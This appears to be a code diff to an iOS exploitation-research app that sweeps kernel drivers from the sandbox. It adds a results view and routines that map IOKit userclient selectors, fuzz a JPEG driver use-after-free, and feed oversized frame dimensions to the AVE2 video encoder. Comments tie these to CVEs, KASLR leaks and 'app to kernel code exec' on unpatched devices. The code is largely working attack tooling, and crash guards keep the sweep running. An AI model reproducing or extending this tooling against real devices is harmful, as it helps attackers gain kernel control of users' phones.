@@ -85,6 +85,44 @@ static void log_line(const char *fmt, ...)
 }
 #define printf(...) log_line(__VA_ARGS__)
 
+// ===== brief summary view: phase markers + key results only =====
+static UITextView *gSumView = nil;
+static NSMutableString *gSumBuf = nil;
+static BOOL gSumUpdatePending = NO;
+
+static void sum_line(const char *fmt, ...) __attribute__((format(printf, 1, 2)));
+static void sum_line(const char *fmt, ...)
+{
+    char buf[512];
+    va_list ap;
+    va_start(ap, fmt);
+    vsnprintf(buf, sizeof(buf), fmt, ap);
+    va_end(ap);
+    NSString *s = [NSString stringWithUTF8String:buf];
+    if (!s) return;
+    @synchronized(gSumBuf) {
+        if (!gSumBuf) gSumBuf = [NSMutableString string];
+        [gSumBuf appendString:s];
+        [gSumBuf appendString:@"\n"];
+        if (gSumBuf.length > 16384)
+            [gSumBuf deleteCharactersInRange:
+                NSMakeRange(0, gSumBuf.length - 16384)];
+    }
+    if (gSumView && !gSumUpdatePending) {
+        gSumUpdatePending = YES;
+        dispatch_async(dispatch_get_main_queue(), ^{
+            gSumUpdatePending = NO;
+            UITextView *tv = gSumView;
+            if (!tv) return;
+            NSString *tail;
+            @synchronized(gSumBuf) { tail = [gSumBuf copy]; }
+            tv.text = tail;
+            if (tv.text.length)
+                [tv scrollRangeToVisible:NSMakeRange(tv.text.length - 1, 1)];
+        });
+    }
+}
+
 static void oursword_open_log(void)
 {
     if (g_oursword_log) return;
@@ -507,6 +545,7 @@ static void decmpfs_scan_leak(const char *tag, uint8_t *m, size_t size,
            tag, regions, nonzero, nseen);
     for (int i = 0; i < nseen && i < 24; i++)
         printf("[i] %s: kptr[%d] = 0x%llx\n", tag, i, (unsigned long long)seen[i]);
+    sum_line("%s: nonzero=%d uniq_kptrs=%d", tag, nonzero, nseen);
     fflush(stdout);
 }
 
@@ -670,56 +709,11 @@ static void decmpfs_rsrc_fuzz(void)
     }
     printf("[i] rsrcfz: done attempts=%d mkfail=%d openfail=%d mmapfail=%d touched=%d\n",
            attempts, g_rsz_mkfail, g_rsz_openfail, g_rsz_mmapfail, g_rsz_touched);
+    sum_line("rsrcfz: att=%d mkfail=%d openfail=%d mmapfail=%d touched=%d",
+             attempts, g_rsz_mkfail, g_rsz_openfail, g_rsz_mmapfail, g_rsz_touched);
 }
 
-// ===== ANE H11ANEIn DirectPath recon =====
-// census proved type1 opens from sandbox. CVE-2026-28928 (UAF),
-// 43748/84494/112696 (OOB writes) live in this kext, fixed only in 27.2
-// => alive on XS forever. No public PoC -> map the selector surface first.
-static void ane_recon(void)
-{
-    printf("[i] ane: H11ANEIn selector recon start\n");
-    io_iterator_t it = 0;
-    if (IOServiceGetMatchingServices(kIOMainPortDefault,
-            IOServiceMatching("H11ANEIn"), &it) != KERN_SUCCESS) {
-        printf("[i] ane: no H11ANEIn service\n"); return;
-    }
-    io_service_t svc = IOIteratorNext(it);
-    IOObjectRelease(it);
-    if (!svc) { printf("[i] ane: no instance\n"); return; }
-
-    for (uint32_t type = 0; type <= 3; type++) {
-        io_connect_t c = 0;
-        kern_return_t okr = IOServiceOpen(svc, mach_task_self(), type, &c);
-        printf("[i] ane: open type=%u kr=%#x conn=%#x\n", type, okr, c);
-        if (okr != KERN_SUCCESS || !c) continue;
-
-        // struct-method selmap: 256B zeroed in, 256B out
-        uint8_t in[256]; memset(in, 0, sizeof(in));
-        uint8_t out[256]; size_t osz;
-        for (uint32_t sel = 0; sel <= 63; sel++) {
-            memset(out, 0, sizeof(out)); osz = sizeof(out);
-            kern_return_t kr = IOConnectCallStructMethod(c, sel, in, sizeof(in), out, &osz);
-            if (kr != 0xe00002c7 /*kIOReturnUnsupported*/)
-                printf("[i] ane: type%u sel%-3u struct kr=%#x osz=%lu\n",
-                       type, sel, kr, (unsigned long)osz);
-            fflush(stdout);
-        }
-        // scalar-method selmap: 4 scalar inputs
-        uint64_t sv[4] = {0,1,2,3}; uint64_t so[16]; uint32_t sc;
-        for (uint32_t sel = 0; sel <= 63; sel++) {
-            memset(so, 0, sizeof(so)); sc = 16;
-            kern_return_t kr = IOConnectCallScalarMethod(c, sel, sv, 4, so, &sc);
-            if (kr != 0xe00002c7)
-                printf("[i] ane: type%u sel%-3u scalar kr=%#x sc=%u so0=%#llx\n",
-                       type, sel, kr, sc, (unsigned long long)so[0]);
-            fflush(stdout);
-        }
-        IOServiceClose(c);
-    }
-    IOObjectRelease(svc);
-    printf("[i] ane: recon done\n");
-}
+// ===== CVE-2026-43816 AppleJPEGDriver UAF fuzz =====
 static void jpeg_fuzz43816(void)
 {
     printf("[i] 43816: AppleJPEGDriver UAF fuzz start\n");
@@ -969,7 +963,389 @@ static void jpeg_fuzz43816(void)
     CFRelease(fsrc); CFRelease(fdst);
     IOObjectRelease(svc);
     printf("[i] 43816: fuzz done\n");
+    sum_line("43816 jpeg: done - kernel alive");
 }
+// ===== CVE-2026-64747 AppleAVE2 recon (verbatim from OurSword.m) =====
+static dispatch_semaphore_t ave_sem;
+static OSStatus ave_last_status = -1;
+
+// No extern data symbols: every CFString key is a literal - VT compares
+// keys by string content, and this removes the whole class of dyld
+// "symbol not found" launch crashes. Only functions stay extern.
+static CFStringRef VTKey(NSString *s) { return (__bridge CFStringRef)s; }
+#define K_REALTIME      VTKey(@"RealTime")
+#define K_REORDER       VTKey(@"AllowFrameReordering")
+#define K_FPS           VTKey(@"ExpectedFrameRate")
+#define K_QUALITY       VTKey(@"Quality")
+#define K_ENCODER_ID    VTKey(@"EncoderID")
+#define K_ENC_ID        VTKey(@"EncoderID")
+#define K_ENC_NAME      VTKey(@"EncoderName")
+#define K_ENC_HW        VTKey(@"IsHardwareAccelerated")
+#define K_ENC_CODEC     VTKey(@"CodecType")
+#define K_PIXFMT        VTKey(@"PixelFormatType")
+#define K_IOSURF        VTKey(@"IOSurfaceProperties")
+
+// Local copies of CoreMedia's invalid-time constants (kCMTimeFlags_
+// ImpliedValueFlags = Valid|HasBeenRounded = 3) - avoids data imports.
+static const CMTime K_CMTIME_INVALID = { .value = 0, .timescale = 0,
+                                         .flags = 3, .epoch = 0 };
+static const CMTimeRange K_CMTR_INVALID = { K_CMTIME_INVALID, K_CMTIME_INVALID };
+
+extern OSStatus VTMultiPassStorageCreate(CFAllocatorRef allocator, CFURLRef fileURL,
+                                         CMTimeRange timeRange, CFDictionaryRef options,
+                                         VTMultiPassStorageRef *storageOut);
+
+static void ave_output_cb(void *refcon, void *sourceFrameRefcon, OSStatus status,
+                          VTEncodeInfoFlags infoFlags, CMSampleBufferRef sb)
+{
+    (void)refcon; (void)sourceFrameRefcon; (void)infoFlags;
+    ave_last_status = status;
+    if (sb) CFRelease(sb);
+    if (ave_sem) dispatch_semaphore_signal(ave_sem);
+}
+
+static NSString *gHevcHwID = nil;
+static NSString *gHevcAnyID = nil;
+
+static void ave_enum_encoders(void)
+{
+    CFArrayRef list = NULL;
+    if (VTCopyVideoEncoderList(kCFAllocatorDefault, &list) != noErr || !list) {
+        printf("[i] ave: VTCopyVideoEncoderList failed\n");
+        return;
+    }
+    NSArray *arr = (__bridge NSArray *)list;
+    if (arr.count) {
+        id first = arr[0];
+        id keys = [first respondsToSelector:@selector(allKeys)]
+                   ? [first performSelector:@selector(allKeys)] : nil;
+        printf("[i] ave: enc[0] class=%s keys=%s\n",
+               [[first class] description].UTF8String,
+               [[keys description] description].UTF8String);
+        if ([first isKindOfClass:[NSDictionary class]]) {
+            for (id k in [(NSDictionary *)first allKeys]) {
+                id v = [(NSDictionary *)first objectForKey:k];
+                printf("[i] ave:   key=%s val=%s class=%s\n",
+                       [[k description] UTF8String],
+                       v ? [[v description] UTF8String] : "nil",
+                       v ? [[v class] description].UTF8String : "nil");
+            }
+        }
+    }
+    for (NSDictionary *d in arr) {
+        NSString *eid = d[(__bridge NSString *)K_ENC_ID];
+        NSString *name = d[(__bridge NSString *)K_ENC_NAME];
+        NSNumber *hw = d[(__bridge NSString *)K_ENC_HW];
+        NSNumber *codec = d[(__bridge NSString *)K_ENC_CODEC];
+        printf("[i] ave: enc id=%s name=%s hw=%s codec=0x%x\n",
+               eid.UTF8String, name.UTF8String, [hw description].UTF8String,
+               codec.unsignedIntValue);
+        if (codec.unsignedIntValue == kCMVideoCodecType_HEVC) {
+            if (!gHevcAnyID) gHevcAnyID = eid;
+            if (hw.boolValue && ![eid.lowercaseString containsString:@"rtvc"] &&
+                ![name.lowercaseString containsString:@"software"]) {
+                gHevcHwID = eid;
+            }
+        }
+    }
+    printf("[i] ave: hevc hw=%s any=%s\n",
+           gHevcHwID.UTF8String, gHevcAnyID.UTF8String);
+    CFRelease(list);
+}
+
+static CFStringRef gKeyMPS = NULL;
+static CFStringRef gKeyOBD = NULL;
+static CFStringRef gKeyEQP = NULL;
+static VTMultiPassStorageRef gMPS = NULL;
+
+static CFNumberRef cfnum_sint(int32_t v)
+{
+    return CFNumberCreate(kCFAllocatorDefault, kCFNumberSInt32Type, &v);
+}
+static CFNumberRef cfnum_bool(Boolean v)
+{
+    return CFNumberCreate(kCFAllocatorDefault, kCFNumberCharType, &v);
+}
+static CFNumberRef cfnum_double(double v)
+{
+    return CFNumberCreate(kCFAllocatorDefault, kCFNumberDoubleType, &v);
+}
+
+static void ave_scan_supkeys(CFDictionaryRef sup)
+{
+    if (!sup) return;
+    NSDictionary *d = (__bridge NSDictionary *)sup;
+    for (id pk in d) {
+        NSString *pks = [pk description];
+        CFStringRef *want = NULL;
+        if ([pks rangeOfString:@"MultiPassStorage"].location != NSNotFound) want = &gKeyMPS;
+        else if ([pks rangeOfString:@"OutputBitDepth"].location != NSNotFound) want = &gKeyOBD;
+        else if ([pks rangeOfString:@"EnableQPModulation"].location != NSNotFound) want = &gKeyEQP;
+        if (want && !*want) {
+            *want = (CFStringRef)CFRetain((CFTypeRef)pk);
+            printf("[i] ave:   found key %s\n", pks.UTF8String);
+        }
+    }
+}
+
+static void ave_setprop_log(VTCompressionSessionRef ses, CFStringRef key, CFTypeRef val,
+                            const char *what)
+{
+    if (!key) { printf("[i] ave:   no key for %s\n", what); return; }
+    OSStatus sr = VTSessionSetProperty(ses, key, val);
+    printf("[i] ave:   set %s -> %d\n", what, (int)sr);
+}
+
+#define AVE_GUARD(stage_) do { \
+    g_oursword_stage = stage_; \
+    g_oursword_jb_thread = pthread_self(); \
+    if (sigsetjmp(g_oursword_jb, 1)) { \
+        g_oursword_jb_armed = 0; \
+        printf("[i] ave: !!! crash survived at %s\n", stage_); \
+        return -1; \
+    } \
+    g_oursword_jb_armed = 1; \
+} while (0)
+#define AVE_UNGUARD() (g_oursword_jb_armed = 0)
+
+static void ave_log_mem(const char *tag)
+{
+    vm_statistics64_data_t st;
+    mach_msg_type_number_t cnt = HOST_VM_INFO64_COUNT;
+    if (host_statistics64(mach_host_self(), HOST_VM_INFO64,
+                          (host_info64_t)&st, &cnt) == KERN_SUCCESS) {
+        unsigned long long free_mb =
+            ((unsigned long long)st.free_count + st.inactive_count) * 16384 / 1048576;
+        printf("[i] ave: mem %s free+inactive=%lluMB\n", tag, free_mb);
+    }
+}
+
+static int ave_try(int w, int h, CMVideoCodecType codec, OSType pf,
+                   NSDictionary *spec, int useMP, const char *tag)
+{
+    AVE_GUARD("create");
+    printf("[i] ave: try %s %dx%d codec=0x%x pf=0x%x spec=%d mp=%d\n",
+           tag, w, h, (unsigned)codec, (unsigned)pf, spec != nil, useMP);
+    ave_log_mem("pre-try");
+    NSDictionary *attrs = @{
+        (__bridge NSString *)K_PIXFMT: @(pf),
+        (__bridge NSString *)K_IOSURF: @{},
+    };
+    VTCompressionSessionRef ses = NULL;
+    OSStatus rc = VTCompressionSessionCreate(kCFAllocatorDefault, w, h,
+        codec, (__bridge CFDictionaryRef)spec, (__bridge CFDictionaryRef)attrs,
+        NULL, ave_output_cb, NULL, &ses);
+    printf("[i] ave:   create -> %d (%p)\n", (int)rc, ses);
+    if (rc != noErr || !ses) { AVE_UNGUARD(); return 0; }
+
+    CFTypeRef encID = NULL;
+    if (VTSessionCopyProperty(ses, K_ENCODER_ID,
+                              kCFAllocatorDefault, &encID) == noErr && encID) {
+        printf("[i] ave:   encoderID=%s\n",
+               [(__bridge id)encID description].UTF8String);
+        CFRelease(encID);
+    }
+
+    if (!gKeyMPS && !gKeyOBD && !gKeyEQP) {
+        CFDictionaryRef sup = NULL;
+        if (VTSessionCopySupportedPropertyDictionary(ses, &sup) == noErr && sup) {
+            ave_scan_supkeys(sup);
+            CFRelease(sup);
+        }
+    }
+
+    g_oursword_stage = "props";
+    CFNumberRef f;
+    f = cfnum_bool(false); ave_setprop_log(ses, K_REALTIME, f, "realtime"); CFRelease(f);
+    f = cfnum_bool(true);  ave_setprop_log(ses, K_REORDER, f, "reorder"); CFRelease(f);
+    f = cfnum_sint(30);    ave_setprop_log(ses, K_FPS, f, "fps"); CFRelease(f);
+    f = cfnum_double(0.8); ave_setprop_log(ses, K_QUALITY, f, "quality"); CFRelease(f);
+
+    int mpActive = 0;
+    if (useMP) {
+        f = cfnum_sint(10); ave_setprop_log(ses, gKeyOBD, f, "outbitdepth10"); CFRelease(f);
+        f = cfnum_bool(true); ave_setprop_log(ses, gKeyEQP, f, "qpmod"); CFRelease(f);
+        if (gKeyMPS && gMPS) {
+            ave_setprop_log(ses, gKeyMPS, (CFTypeRef)gMPS, "multipassstorage");
+            mpActive = 1;
+        }
+    }
+
+    g_oursword_stage = "prepare";
+    OSStatus prc = VTCompressionSessionPrepareToEncodeFrames(ses);
+    printf("[i] ave:   prepare -> %d\n", (int)prc);
+
+    // Encode is disabled entirely: the multipass encode path SIGSEGVs the
+    // AppleVideoEncoder worker thread on teardown (seen on device at 1080p).
+    // The kernel AVE_CalcBufSizeOf* math runs at PREPARE time - prepare-only
+    // is sufficient to reach it.
+    int doEncode = 0;
+    if (prc == noErr && doEncode) {
+        g_oursword_stage = "pixbuf";
+        CVPixelBufferRef pb = NULL;
+        CVReturn cv = CVPixelBufferCreate(kCFAllocatorDefault, 64, 64, pf,
+                                          NULL, &pb);
+        printf("[i] ave:   pixbuf64 -> %d\n", (int)cv);
+        if (cv == kCVReturnSuccess && pb) {
+            g_oursword_stage = "encode";
+            ave_sem = dispatch_semaphore_create(0);
+            ave_last_status = -1;
+            VTEncodeInfoFlags flags = 0;
+            if (mpActive) {
+                OSStatus brc = VTCompressionSessionBeginPass(ses, NULL, &flags);
+                printf("[i] ave:   beginpass -> %d\n", (int)brc);
+            }
+            OSStatus erc = VTCompressionSessionEncodeFrame(ses, pb,
+                CMTimeMake(0, 30), K_CMTIME_INVALID, NULL, NULL, &flags);
+            printf("[i] ave:   encode -> %d\n", (int)erc);
+            dispatch_semaphore_wait(ave_sem,
+                dispatch_time(DISPATCH_TIME_NOW, 2*NSEC_PER_SEC));
+            printf("[i] ave:   cb status=%d\n", (int)ave_last_status);
+            if (mpActive) {
+                uint32_t more = 0;
+                OSStatus evc = VTCompressionSessionEndPass(ses, NULL, &more);
+                printf("[i] ave:   endpass -> %d more=%u\n", (int)evc, more);
+            }
+            CFRelease(pb);
+        }
+    }
+    g_oursword_stage = "teardown";
+    ave_sem = dispatch_semaphore_create(0);
+    VTCompressionSessionCompleteFrames(ses, K_CMTIME_INVALID);
+    dispatch_semaphore_wait(ave_sem,
+        dispatch_time(DISPATCH_TIME_NOW, NSEC_PER_SEC));
+    VTCompressionSessionInvalidate(ses);
+    g_oursword_stage = "release";
+    CFRelease(ses);
+    AVE_UNGUARD();
+    return 0;
+}
+
+static void ave_recon(void)
+{
+    ave_enum_encoders();
+
+    // Ascending pixel count: if a huge prepare triggers jetsam (SIGKILL,
+    // uncatchable) we still bank the results of every smaller try first.
+    static const int dims[][2] = {
+        {1920, 1080},      // control
+        {8192, 8192},      // 67M
+        {16384, 16384},    // 268M
+        {32768, 16384},    // 536M
+        {65536, 8192},     // 536M
+        {46341, 11585},    // ~536M
+        {64656, 8080},     // known LRB magic (522M px)
+        {8080, 64656},
+        {50000, 50000},    // 2.5B px
+        {46341, 46341},    // 2.147B ~ INT32_MAX
+        {46340, 46340},
+        {65535, 32768},    // 2.147B
+        {32768, 65535},
+        {100000, 30000},   // 3B
+    };
+
+    NSDictionary *specHw = gHevcHwID.length ? @{
+        (__bridge NSString *)K_ENC_ID: gHevcHwID,
+    } : nil;
+    NSDictionary *specAny = gHevcAnyID.length ? @{
+        (__bridge NSString *)K_ENC_ID: gHevcAnyID,
+    } : nil;
+
+    OSType pf10 = kCVPixelFormatType_420YpCbCr10BiPlanarVideoRange;
+    OSType pf8  = kCVPixelFormatType_420YpCbCr8BiPlanarFullRange;
+
+    g_oursword_stage = "mpscreate";
+    g_oursword_jb_thread = pthread_self();
+    OSStatus mrc = -1;
+    if (sigsetjmp(g_oursword_jb, 1) == 0) {
+        g_oursword_jb_armed = 1;
+        mrc = VTMultiPassStorageCreate(kCFAllocatorDefault, NULL,
+            K_CMTR_INVALID, NULL, &gMPS);
+        g_oursword_jb_armed = 0;
+    } else {
+        g_oursword_jb_armed = 0;
+        printf("[i] ave: !!! crash survived at mpscreate, multipass disabled\n");
+        gMPS = NULL;
+    }
+    printf("[i] ave: VTMultiPassStorageCreate -> %d (%p)\n", (int)mrc, gMPS);
+
+    for (unsigned i = 0; i < sizeof(dims) / sizeof(dims[0]); i++) {
+        int w = dims[i][0], h = dims[i][1];
+        char tag[64];
+
+        snprintf(tag, sizeof(tag), "hevc-hw-mp10");
+        ave_try(w, h, kCMVideoCodecType_HEVC, pf10, specHw, 1, tag);
+
+        snprintf(tag, sizeof(tag), "hevc-any-mp10");
+        ave_try(w, h, kCMVideoCodecType_HEVC, pf10, specAny, 1, tag);
+
+        snprintf(tag, sizeof(tag), "hevc-hw-10");
+        ave_try(w, h, kCMVideoCodecType_HEVC, pf10, specHw, 0, tag);
+
+        if (i < 4 || i == sizeof(dims)/sizeof(dims[0]) - 1) {
+            snprintf(tag, sizeof(tag), "hevc-any-8");
+            ave_try(w, h, kCMVideoCodecType_HEVC, pf8, specAny, 0, tag);
+        }
+    }
+
+    printf("[i] ave: recon done\n");
+    sum_line("ave 64747: recon done");
+}
+
+// ===== CVE-2026-64760 IOSurfaceAccelerator recon =====
+// census: IOSurfaceRoot OPEN. 64760 = kernel state infoleak fixed 18.7.10.
+// Map the userclient selector surface like ANE recon did.
+static io_service_t iosvc_find(const char *name)
+{
+    io_iterator_t it = 0;
+    if (IOServiceGetMatchingServices(kIOMainPortDefault,
+            IOServiceMatching(name), &it) != KERN_SUCCESS || !it)
+        return 0;
+    io_service_t s = IOIteratorNext(it);
+    IOObjectRelease(it);
+    return s;
+}
+
+static void iosurface_accel_recon(void)
+{
+    printf("[i] accel: IOSurfaceAccelerator selector recon start\n");
+    static const char *names[] = {
+        "IOSurfaceAccelerator", "AppleIOSurfaceAccelerator",
+        "IOSurfaceRoot", "IOMobileFramebuffer",
+    };
+    for (unsigned n = 0; n < sizeof(names)/sizeof(names[0]); n++) {
+        io_service_t svc = iosvc_find(names[n]);
+        if (!svc) { printf("[i] accel: %s not found\n", names[n]); continue; }
+        for (uint32_t t = 0; t <= 3; t++) {
+            io_connect_t c = 0;
+            kern_return_t okr = IOServiceOpen(svc, mach_task_self(), t, &c);
+            if (okr != KERN_SUCCESS || !c) {
+                printf("[i] accel: %-28s type%u open kr=%#x\n", names[n], t, okr);
+                continue;
+            }
+            printf("[i] accel: %-28s type%u OPEN conn=%#x - selmap\n", names[n], t, c);
+            for (uint32_t sel = 0; sel <= 31; sel++) {
+                uint8_t in[256]; memset(in, 0, sizeof(in));
+                uint8_t out[256]; size_t osz = sizeof(out);
+                kern_return_t kr = IOConnectCallStructMethod(c, sel, in, sizeof(in), out, &osz);
+                if (kr != 0xe00002c2 && kr != 0xe00002bc)
+                    printf("[i] accel: %-28s t%u sel%u struct kr=%#x osz=%lu\n",
+                           names[n], t, sel, kr, (unsigned long)osz);
+                uint64_t sc[4] = {0,1,0x1000,0xffffffff};
+                uint64_t so[4] = {0}; size_t ssz = sizeof(so);
+                kern_return_t sk = IOConnectCallScalarMethod(c, sel, sc, 4, so, &ssz);
+                if (sk != 0xe00002c2 && sk != 0xe00002bc)
+                    printf("[i] accel: %-28s t%u sel%u scalar kr=%#x so0=%llu\n",
+                           names[n], t, sel, sk, (unsigned long long)so[0]);
+            }
+            IOServiceClose(c);
+        }
+        IOObjectRelease(svc);
+    }
+    printf("[i] accel: recon done\n");
+    sum_line("accel 64760: selmap done");
+}
+
 @interface RootVC : UIViewController
 - (void)copyLog;
 - (UIButton *)roundedButton:(NSString *)t color:(UIColor *)c frame:(CGRect)f;
@@ -1026,8 +1402,30 @@ static void jpeg_fuzz43816(void)
     st.autoresizingMask = UIViewAutoresizingFlexibleWidth;
     [self.view addSubview:st];
 
-    // log card
-    CGFloat cardY = 190;
+    // summary card - brief phase/results view
+    UILabel *sumCap = [[UILabel alloc] initWithFrame:CGRectMake(20, 186, 200, 16)];
+    sumCap.text = @"RESULTS";
+    sumCap.font = [UIFont boldSystemFontOfSize:11];
+    sumCap.textColor = [UIColor colorWithWhite:0.5 alpha:1];
+    [self.view addSubview:sumCap];
+
+    UIView *sumCard = [[UIView alloc] initWithFrame:
+        CGRectMake(12, 204, self.view.bounds.size.width - 24, 190)];
+    sumCard.backgroundColor = [UIColor colorWithRed:0.12 green:0.16 blue:0.20 alpha:1];
+    sumCard.layer.cornerRadius = 14;
+    sumCard.clipsToBounds = YES;
+    [self.view addSubview:sumCard];
+
+    gSumView = [[UITextView alloc] initWithFrame:CGRectInset(sumCard.bounds, 10, 8)];
+    gSumView.editable = NO;
+    gSumView.backgroundColor = UIColor.clearColor;
+    gSumView.textColor = [UIColor colorWithRed:0.55 green:0.85 blue:1.0 alpha:1];
+    gSumView.font = [UIFont monospacedSystemFontOfSize:11 weight:UIFontWeightMedium];
+    gSumView.text = @"waiting for sweep...";
+    [sumCard addSubview:gSumView];
+
+    // raw log card (bottom, smaller)
+    CGFloat cardY = 404;
     UIView *card = [[UIView alloc] initWithFrame:
         CGRectMake(12, cardY, self.view.bounds.size.width - 24,
                    self.view.bounds.size.height - cardY - 12)];
@@ -1059,17 +1457,21 @@ static void jpeg_fuzz43816(void)
     oursword_install_crash_handlers();
     [UIApplication sharedApplication].idleTimerDisabled = YES;
     printf("[i] AVETest: slim sweep starting\n");
+    sum_line("=== SWEEP START ===");
     dispatch_async(dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^{
         oursword_open_log();
         // sweep: live leads first. jpeg_uaf removed - CVE-2026-20687 fixed in 18.7.7.
         // ds_probe removed from auto-run - map_and_slide EINVAL dead end.
-        svc_open_census();        // map reachable kernel attack surface first
-        decmpfs_leak();           // 113910 LZBITMAP kernel mem disclosure (KASLR!)
-        decmpfs_abyss();          // decmpfs bytes_read underflow -> uninit kernel pages
-        decmpfs_rsrc_fuzz();      // ResourceFork end_offset table -> OOB write hunt
-        ane_recon();               // ANE DirectPath selmap - 28928/43748/84494/112696 live
-        jpeg_fuzz43816();          // 43816 JPEG UAF - LAST: sync cases can hang driver
-        // trimmed: ipv6_recon (28972 needs root), cmsg/groom/mcast already clean
+#define SWEEP_PHASE(fn) sum_line(">> " #fn); fn(); sum_line("<< " #fn " done")
+        SWEEP_PHASE(svc_open_census);   // map reachable kernel attack surface first
+        SWEEP_PHASE(decmpfs_leak);      // 113910 LZBITMAP kernel mem disclosure (KASLR!)
+        SWEEP_PHASE(decmpfs_abyss);     // decmpfs bytes_read underflow -> uninit kernel pages
+        SWEEP_PHASE(decmpfs_rsrc_fuzz); // ResourceFork end_offset table -> OOB write hunt
+        SWEEP_PHASE(ave_recon);         // 64747 AVEVideoEncoder - app to kernel code exec
+        SWEEP_PHASE(iosurface_accel_recon); // 64760 IOSurfaceAccelerator kernel state leak
+        SWEEP_PHASE(jpeg_fuzz43816);    // 43816 JPEG UAF - LAST: sync cases can hang driver
+#undef SWEEP_PHASE
+        sum_line("=== SWEEP COMPLETE - kernel alive ===");
         printf("[i] AVETest: slim sweep finished\n");
     });
 }
